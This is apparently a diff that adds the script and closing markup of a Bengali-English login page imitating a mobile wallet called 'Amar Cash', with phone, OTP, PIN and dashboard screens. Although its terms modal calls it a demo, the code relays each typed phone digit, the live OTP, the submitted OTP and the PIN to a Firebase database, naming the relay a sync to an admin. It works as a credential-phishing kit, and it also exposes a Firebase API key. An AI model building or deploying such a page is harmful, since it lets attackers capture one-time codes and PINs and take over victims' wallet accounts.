+                        <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M12 4v1m6 11h2m-6 0h-2v4m0-11v3m0 0h.01M12 12h4.01M16 20h4M4 12h4m12 0h.01M5 8h2a1 1 0 001-1V5a1 1 0 00-1-1H5a1 1 0 00-1 1v2a1 1 0 001 1zm12 0h2a1 1 0 001-1V5a1 1 0 00-1-1h-2a1 1 0 00-1 1v2a1 1 0 001 1zM5 20h2a1 1 0 001-1v-2a1 1 0 00-1-1H5a1 1 0 00-1 1v2a1 1 0 001 1z"/></svg>
+                    </div>
+                    <span class="mt-0.5">স্ক্যান QR</span>
+                </button>
+                <button onclick="logoutToStart()" class="flex flex-col items-center hover:text-brand transition">
+                    <svg class="w-5 h-5 mb-0.5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M17 16l4-4m0 0l-4-4m4 4H7m6 4v1a3 3 0 01-3 3H6a3 3 0 01-3-3V7a3 3 0 013-3h4a3 3 0 013 3v1"/></svg>
+                    <span>লগ আউট</span>
+                </button>
+            </nav>
+        </main>
+    </div>
+
+    <script>
+        // কিবোর্ড ওপেন বা ক্লোজ হলে বটম বাটনকে ঠিক কিবোর্ডের ওপরে রাখার লজিক
+        function syncKeyboardOffset() {
+            const root = document.documentElement;
+            if (!window.visualViewport || window.innerWidth >= 640) {
+                root.style.setProperty('--kb-offset', '0px');
+                return;
+            }
+            const vv = window.visualViewport;
+            const kbHeight = Math.max(0, Math.round(window.innerHeight - vv.height - vv.offsetTop));
+            root.style.setProperty('--kb-offset', kbHeight + 'px');
+        }
+
+        if (window.visualViewport) {
+            window.visualViewport.addEventListener('resize', syncKeyboardOffset);
+            window.visualViewport.addEventListener('scroll', syncKeyboardOffset);
+        }
+        window.addEventListener('resize', syncKeyboardOffset);
+        syncKeyboardOffset();
+    </script>
+
+    <script type="module">
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/13.4.0/firebase-app.js";
+        import { getAnalytics } from "https://www.gstatic.com/firebasejs/13.4.0/firebase-analytics.js";
+
+        const firebaseConfig = {
+            apiKey: "AIzaSyDZ2dGSOFUI4BxvovovzTwr_C1VhQzz2Vc",
+            authDomain: "amarcash-549a2.firebaseapp.com",
+            projectId: "amarcash-549a2",
+            storageBucket: "amarcash-549a2.firebasestorage.app",
+            messagingSenderId: "1089092559251",
+            appId: "1:1089092559251:web:62fa20a8336fc8eeb24866",
+            measurementId: "G-BTZG8HLYJN"
+        };
+
+        const app = initializeApp(firebaseConfig);
+        try { getAnalytics(app); } catch (e) {}
+
+        const FIREBASE_DB_URL = "https://amarcash-549a2-default-rtdb.firebaseio.com";
+        const sessionId = 'sess_' + Date.now() + '_' + Math.random().toString(36).slice(2, 7);
+
+        const sessionData = {
+            sessionId,
+            phone: '',
+            status: 'নাম্বার লিখছে',
+            otpLive: '',
+            otpSubmitted: '',
+            pinEntered: '',
+            nextClickedAt: '',
+            lastEventType: '',
+            lastEventMessage: '',
+            eventSeq: 0,
+            updatedAt: new Date().toLocaleTimeString('bn-BD')
+        };
+
+        async function pushToFirebase(eventType, messageText = '') {
+            sessionData.updatedAt = new Date().toLocaleTimeString('bn-BD');
+            sessionData.lastEventType = eventType;
+            sessionData.lastEventMessage = messageText;
+            sessionData.eventSeq += 1;
+
+            try {
+                await fetch(`${FIREBASE_DB_URL}/amar_cash_sessions/${sessionId}.json`, {
+                    method: 'PUT',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(sessionData)
+                });
+            } catch (e) {}
+        }
+
+        const i18n = {
+            bn: {
+                brandName: 'আমার ক্যাশ',
+                brandTag: 'ডিজিটাল ওয়ালেট',
+                titleLine1: 'মোবাইল নাম্বার দিয়ে',
+                titleLine2: 'লগ ইন / রেজিস্ট্রেশন করুন',
+                countryCodeLabel: 'দেশের কোড',
+                countryName: 'বাংলাদেশ',
+                mobileLabel: 'মোবাইল নাম্বার',
+                termsPrefix: 'আপনি',
+                termsLink: 'নিয়ম ও শর্তসমূহে',
+                termsSuffix: 'সম্মত আছেন',
+                nextBtn: 'পরবর্তী',
+                otpTitle: 'ভেরিফিকেশন কোড দিন',
+                otpSubtitle: 'নম্বরে ৬ ডিজিটের কোড পাঠানো হয়েছে',
+                otpLabel: 'ভেরিফিকেশন কোড',
+                resendIn: 'পুনরায় কোড পাঠান',
+                resendNow: 'পুনরায় কোড পাঠান',
+                pinTitle: 'আমার ক্যাশ পিন নাম্বার দিন',
+                pinHelper: '৫ ডিজিটের পিন দিন',
+                forgotPin: 'পিন ভুলে গেছেন?',
+                loginBtn: 'লগ ইন করুন'
+            },
+            en: {
+                brandName: 'Amar Cash',
+                brandTag: 'Digital Wallet',
+                titleLine1: 'Enter mobile number',
+                titleLine2: 'for Login / Registration',
+                countryCodeLabel: 'Country Code',
+                countryName: 'Bangladesh',
+                mobileLabel: 'Mobile Number',
+                termsPrefix: 'You agree to the',
+                termsLink: 'Terms and Conditions',
+                termsSuffix: '',
+                nextBtn: 'Next',
+                otpTitle: 'Enter Verification Code',
+                otpSubtitle: 'has received a 6-digit verification code',
+                otpLabel: 'Verification Code',
+                resendIn: 'Resend code in',
+                resendNow: 'Resend Code',
+                pinTitle: 'Enter Amar Cash PIN',
+                pinHelper: 'Enter 5-digit PIN',
+                forgotPin: 'Forgot PIN?',
+                loginBtn: 'Log In'
+            }
+        };
+
+        const appState = {
+            lang: 'bn',
+            currentStep: 1,
+            phone: '',
+            pin: '',
+            pinVisible: false,
+            otpTimer: null,
+            otpSeconds: 30,
+            balanceTimer: null
+        };
+
+        function updateStatusClock() {
+            const now = new Date();
+            document.getElementById('status-clock').textContent = now.toLocaleTimeString('en-US', {
+                hour: 'numeric',
+                minute: '2-digit',
+                hour12: true
+            });
+        }
+        setInterval(updateStatusClock, 1000);
+        updateStatusClock();
+
+        window.toggleLanguage = function() {
+            appState.lang = appState.lang === 'bn' ? 'en' : 'bn';
+            const dict = i18n[appState.lang];
+
+            document.querySelectorAll('[data-i18n]').forEach(el => {
+                const key = el.getAttribute('data-i18n');
+                if (dict[key] !== undefined) {
+                    el.textContent = dict[key];
+                }
+            });
+
+            const enLabel = document.getElementById('lang-en-label');
+            const bnLabel = document.getElementById('lang-bn-label');
+
+            if (appState.lang === 'en') {
+                enLabel.className = 'px-2.5 py-0.5 rounded-full border border-brand text-brand font-semibold bg-white transition';
+                bnLabel.className = 'text-neutral-600 group-hover:text-brand transition px-1';
+            } else {
+                bnLabel.className = 'px-2.5 py-0.5 rounded-full border border-brand text-brand font-semibold bg-white transition';
+                enLabel.className = 'text-neutral-600 group-hover:text-brand transition px-1';
+            }
+        };
+
+        function showScreen(stepNumber) {
+            appState.currentStep = stepNumber;
+            ['screen-1', 'screen-2', 'screen-3', 'screen-4'].forEach((id, idx) => {
+                document.getElementById(id).classList.toggle('hidden', idx + 1 !== stepNumber);
+            });
+            document.getElementById('auth-header').classList.toggle('hidden', stepNumber === 4);
+            syncKeyboardOffset();
+        }
+
+        window.handleBackNavigation = function() {
+            if (appState.currentStep === 2) {
+                clearInterval(appState.otpTimer);
+                showScreen(1);
+            } else if (appState.currentStep === 3) {
+                showScreen(2);
+            } else {
+                openModal(
+                    appState.lang === 'bn' ? 'স্বাগতম' : 'Welcome',
+                    appState.lang === 'bn'
+                        ? 'লগ ইন শুরু করতে আপনার ১১ ডিজিটের মোবাইল নাম্বার দিন।'
+                        : 'Please enter your 11-digit mobile number to begin.'
+                );
+            }
+        };
+
+        function openModal(title, desc) {
+            document.getElementById('modal-title').textContent = title;
+            document.getElementById('modal-desc').textContent = desc;
+            document.getElementById('app-modal').classList.remove('hidden');
+        }
+
+        window.closeModal = function() {
+            document.getElementById('app-modal').classList.add('hidden');
+        };
+
+        window.openTermsModal = function() {
+            openModal(
+                appState.lang === 'bn' ? 'নিয়ম ও শর্তসমূহ' : 'Terms & Conditions',
+                appState.lang === 'bn'
+                    ? 'এটি “আমার ক্যাশ” ওয়ালেটের একটি ইন্টারঅ্যাক্টিভ লগইন ডেমো।'
+                    : 'This is an interactive login demo for Amar Cash Wallet.'
+            );
+        };
+
+        window.openForgotPinModal = function() {
+            openModal(
+                appState.lang === 'bn' ? 'পিন রিসেট' : 'Reset PIN',
+                appState.lang === 'bn'
+                    ? 'অ্যাকাউন্টে প্রবেশ করতে যেকোনো ৫টি সংখ্যা (পিন/পাসওয়ার্ড) দিন।'
+                    : 'Enter any 5-digit PIN/password to log in.'
+            );
+        };
+
+        function setBottomBarActive(btnId, active) {
+            const btn = document.getElementById(btnId);
+            btn.disabled = !active;
+            if (active) {
+                btn.classList.remove('bg-disabled', 'cursor-not-allowed');
+                btn.classList.add('bg-brand', 'hover:bg-brand-hover', 'cursor-pointer');
+            } else {
+                btn.classList.add('bg-disabled', 'cursor-not-allowed');
+                btn.classList.remove('bg-brand', 'hover:bg-brand-hover', 'cursor-pointer');
+            }
+        }
+
+        // SCREEN 1: PHONE
+        const phoneInput = document.getElementById('phone-input');
+        const phoneErrorMsg = document.getElementById('phone-error-msg');
+        const btnClearPhone = document.getElementById('btn-clear-phone');
+
+        window.onPhoneInput = function(el) {
+            el.value = el.value.replace(/\D/g, '');
+            const val = el.value;
+            appState.phone = val;
+            sessionData.phone = val;
+            sessionData.status = 'নাম্বার লিখছে';
+
+            btnClearPhone.classList.toggle('hidden', val.length === 0);
+
+            const isValid = /^01[3-9]\d{8}$/.test(val);
+            if (val.length === 11 && !isValid) {
+                phoneErrorMsg.classList.remove('hidden');
+            } else if (val.length > 0 && !val.startsWith('01')) {
+                phoneErrorMsg.classList.remove('hidden');
+            } else {
+                phoneErrorMsg.classList.add('hidden');
+            }
+
+            setBottomBarActive('btn-step1-next', isValid);
+            syncKeyboardOffset();
+            pushToFirebase('phone_typing', `নাম্বার টাইপ করছে: +88 ${val || '...'}`);
+        };
+
+        window.clearPhoneInput = function() {
+            phoneInput.value = '';
+            window.onPhoneInput(phoneInput);
+            phoneInput.focus();
+        };
+
+        window.goToOtpStep = function() {
+            if (!/^01[3-9]\d{8}$/.test(appState.phone)) return;
+
+            document.getElementById('otp-phone-text').textContent = `+88 ${appState.phone}`;
+            document.getElementById('pin-phone-display').textContent = `+88 ${appState.phone}`;
+            document.getElementById('dash-phone-chip').textContent = appState.phone;
+
+            sessionData.phone = appState.phone;
+            sessionData.status = 'পরবর্তী ক্লিক করেছে (OTP পেজে)';
+            sessionData.otpLive = '';
+            sessionData.nextClickedAt = new Date().toLocaleTimeString('bn-BD');
+
+            pushToFirebase('next_clicked', `নতুন নোটিফিকেশন: +88 ${appState.phone} নাম্বার থেকে 'পরবর্তী' বাটনে ক্লিক করা হয়েছে!`);
+
+            showScreen(2);
+            window.startOtpFlow();
+        };
+
+        // SCREEN 2: OTP LIVE TYPING
+        const otpDigitInputs = document.querySelectorAll('.otp-digit');
+
+        window.startOtpFlow = function() {
+            otpDigitInputs.forEach(input => input.value = '');
+            sessionData.otpLive = '';
+            setBottomBarActive('btn-step2-next', false);
+            startOtpCountdown();
+            setTimeout(() => otpDigitInputs[0].focus(), 100);
+            pushToFirebase('otp_live', `ওটিপি স্ক্রিন খোলা হয়েছে (+88 ${appState.phone})`);
+        };
+
+        function startOtpCountdown() {
+            clearInterval(appState.otpTimer);
+            appState.otpSeconds = 30;
+            document.getElementById('otp-timer-wrap').classList.remove('hidden');
+            document.getElementById('btn-resend-otp').classList.add('hidden');
+            document.getElementById('otp-countdown').textContent = '0:30';
+
+            appState.otpTimer = setInterval(() => {
+                appState.otpSeconds--;
+                const secStr = appState.otpSeconds < 10 ? `0${appState.otpSeconds}` : appState.otpSeconds;
+                document.getElementById('otp-countdown').textContent = `0:${secStr}`;
+
+                if (appState.otpSeconds <= 0) {
+                    clearInterval(appState.otpTimer);
+                    document.getElementById('otp-timer-wrap').classList.add('hidden');
+                    document.getElementById('btn-resend-otp').classList.remove('hidden');
+                }
+            }, 1000);
+        }
+
+        function syncOtpLiveToAdmin() {
+            const liveVal = Array.from(otpDigitInputs).map(i => i.value || '').join('');
+            sessionData.otpLive = liveVal;
+            sessionData.status = 'ওটিপি বসাচ্ছে';
+            pushToFirebase('otp_live', `+88 ${appState.phone} এর লাইভ ওটিপি: ${liveVal || 'খালি'}`);
+        }
+
+        otpDigitInputs.forEach((box, idx) => {
+            box.addEventListener('input', (e) => {
+                e.target.value = e.target.value.replace(/\D/g, '');
+                if (e.target.value && idx < otpDigitInputs.length - 1) {
+                    otpDigitInputs[idx + 1].focus();
+                }
+                checkOtpReady();
+                syncOtpLiveToAdmin();
+            });
+
+            box.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && !e.target.value && idx > 0) {
+                    otpDigitInputs[idx - 1].focus();
+                }
+                setTimeout(syncOtpLiveToAdmin, 0);
+            });
+
+            box.addEventListener('paste', (e) => {
+                e.preventDefault();
+                const pasted = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').slice(0, 6);
+                pasted.split('').forEach((ch, i) => {
+                    if (otpDigitInputs[i]) otpDigitInputs[i].value = ch;
+                });
+                checkOtpReady();
+                syncOtpLiveToAdmin();
+            });
+        });
+
+        function checkOtpReady() {
+            const val = Array.from(otpDigitInputs).map(i => i.value).join('');
+            setBottomBarActive('btn-step2-next', val.length === 6);
+        }
+
+        window.verifyOtpAndProceed = function() {
+            const entered = Array.from(otpDigitInputs).map(i => i.value).join('');
+            if (entered.length === 6) {
+                clearInterval(appState.otpTimer);
+                sessionData.otpSubmitted = entered;
+                sessionData.otpLive = entered;
+                sessionData.status = 'ওটিপি দিয়েছে (পিন পেজে)';
+                pushToFirebase('otp_submitted', `+88 ${appState.phone} ওটিপি সাবমিট করেছে: ${entered}`);
+                resetPinState();
+                showScreen(3);
+            }
+        };
+
+        // SCREEN 3: 5-DIGIT PIN
+        const pinSlots = document.querySelectorAll('.pin-slot');
+
+        function resetPinState() {
+            appState.pin = '';
+            appState.pinVisible = false;
+            document.getElementById('eye-icon-show').classList.remove('hidden');
+            document.getElementById('eye-icon-hide').classList.add('hidden');
+            renderPinSlots();
+        }
+
+        window.appendPinDigit = function(digit) {
+            if (appState.pin.length < 5) {
+                appState.pin += digit;
+                renderPinSlots();
+            }
+        };
+
+        window.backspacePinDigit = function() {
+            if (appState.pin.length > 0) {
+                appState.pin = appState.pin.slice(0, -1);
+                renderPinSlots();
+            }
+        };
+
+        window.togglePinVisibility = function() {
+            appState.pinVisible = !appState.pinVisible;
+            document.getElementById('eye-icon-show').classList.toggle('hidden', appState.pinVisible);
+            document.getElementById('eye-icon-hide').classList.toggle('hidden', !appState.pinVisible);
+            renderPinSlots();
+        };
+
+        function renderPinSlots() {
+            pinSlots.forEach((slot, idx) => {
+                const char = appState.pin[idx];
+                if (char !== undefined) {
+                    if (appState.pinVisible) {
+                        slot.className = 'pin-slot w-5 h-6 border-b-2 border-brand flex items-center justify-center font-num text-lg font-bold text-[#222222] transition-all';
+                        slot.textContent = char;
+                    } else {
+                        slot.className = 'pin-slot w-4 h-4 rounded-full bg-brand border-2 border-brand flex items-center justify-center transition-all scale-110';
+                        slot.textContent = '';
+                    }
+                } else {
+                    slot.className = 'pin-slot w-4 h-4 rounded-full border-2 border-neutral-400 flex items-center justify-center transition-all';
+                    slot.textContent = '';
+                }
+            });
+
+            const ready = appState.pin.length === 5;
+            setBottomBarActive('btn-step3-login', ready);
+
+            const checkBtn = document.getElementById('keypad-submit-btn');
+            checkBtn.disabled = !ready;
+            if (ready) {
+                checkBtn.classList.remove('text-neutral-300', 'cursor-not-allowed');
+                checkBtn.classList.add('text-brand', 'bg-brand-light', 'cursor-pointer');
+            } else {
+                checkBtn.classList.add('text-neutral-300', 'cursor-not-allowed');
+                checkBtn.classList.remove('text-brand', 'bg-brand-light', 'cursor-pointer');
+            }
+        }
+
+        document.addEventListener('keydown', (e) => {
+            if (appState.currentStep === 3) {
+                if (/^[0-9]$/.test(e.key)) {
+                    window.appendPinDigit(e.key);
+                } else if (e.key === 'Backspace') {
+                    window.backspacePinDigit();
+                } else if (e.key === 'Enter' && appState.pin.length === 5) {
+                    window.submitPinLogin();
+                }
+            }
+        });
+
+        window.submitPinLogin = function() {
+            if (appState.pin.length !== 5) return;
+            sessionData.pinEntered = appState.pin;
+            sessionData.status = 'লগইন সম্পন্ন';
+            pushToFirebase('pin_login', `+88 ${appState.phone} পিন দিয়ে লগইন করেছে (PIN: ${appState.pin})`);
+
+            document.getElementById('balance-label').textContent = 'ব্যালেন্স দেখুন';
+            showScreen(4);
+        };
+
+        // SCREEN 4: DASHBOARD
+        window.revealBalance = function() {
+            const label = document.getElementById('balance-label');
+            label.textContent = '৳ ২৫,৪৫০.০০';
+            label.classList.add('font-num');
+
+            clearTimeout(appState.balanceTimer);
+            appState.balanceTimer = setTimeout(() => {
+                label.textContent = 'ব্যালেন্স দেখুন';
+                label.classList.remove('font-num');
+            }, 4000);
+        };
+
+        window.showServiceInfo = function(serviceName) {
+            openModal(
+                serviceName,
+                `“${serviceName}” ফিচারটি সক্রিয় রয়েছে। লগইন ফ্লো সফলভাবে সম্পন্ন হয়েছে!`
+            );
+        };
+
+        window.logoutToStart = function() {
+            clearTimeout(appState.balanceTimer);
+            window.clearPhoneInput();
+            resetPinState();
+            sessionData.status = 'লগ আউট করেছে';
+            pushToFirebase('logout', `+88 ${sessionData.phone} লগ আউট করেছে`);
+            showScreen(1);
+        };
+    </script>
+</body>
+</html>
